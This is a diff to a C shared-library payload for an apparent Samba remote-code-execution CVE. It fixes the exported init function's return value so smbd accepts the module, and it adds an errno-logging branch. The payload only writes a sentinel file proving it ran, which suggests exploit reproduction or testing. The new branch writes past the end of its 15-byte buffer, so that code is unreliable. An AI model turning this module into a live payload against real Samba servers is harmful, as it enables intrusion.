@@ -20,8 +20,12 @@ static long raw_syscall(long n, long a, long b, long c, long d, long e, long f)
  * .init_array machinery the build does not wire), and no symbol means the
  * dlsym miss unloads before any side effect. The export IS the CVE
  * payload-module contract. */
+/* init contract: samba's loader treats the return as an NTSTATUS - the
+ * payload runs fire-and-forget and returns 0 (a void signature leaves RAX
+ * holding the last raw_syscall result, which read as 0xfffffffe/-2 and
+ * aborted the init in smbd's view) */
 __attribute__((visibility("default")))
-void samba_init_module(void)
+long samba_init_module(void)
 {
     const char path[] = "/scratch/rce-sentinel";
     char record[] = "P6-loaded-uid=\n";
@@ -48,5 +52,24 @@ void samba_init_module(void)
     if (fd >= 0) {
         raw_syscall(1, fd, (long)record, i, 0, 0, 0); /* write */
         raw_syscall(3, fd, 0, 0, 0, 0, 0);            /* close */
+    } else {
+        /* the diagnostic channel: raw errno of the failed openat (the
+         * run-127 'initialization failed 0xfffffffe'_ENOENT mystery) */
+        char dpath[] = "/scratch/p6-mod.txt";
+        char drec[] = "P6-open-errno=";
+        long dfd = raw_syscall(257, -100, (long)dpath, 01 | 0100 | 01000, 0644, 0, 0);
+        if (dfd >= 0) {
+            char neg[12];
+            int j = 0;
+            long e = -fd, q = e;
+            int k = 14;
+            while (q > 0) { neg[j++] = (char)('0' + (int)(q % 10)); q /= 10; }
+            while (j > 0) drec[k++] = neg[--j];
+            drec[k++] = '\n';
+            raw_syscall(1, dfd, (long)drec, k, 0, 0, 0);
+            raw_syscall(3, dfd, 0, 0, 0, 0, 0);
+        }
+        fd = 0;
     }
+    return 0;
 }
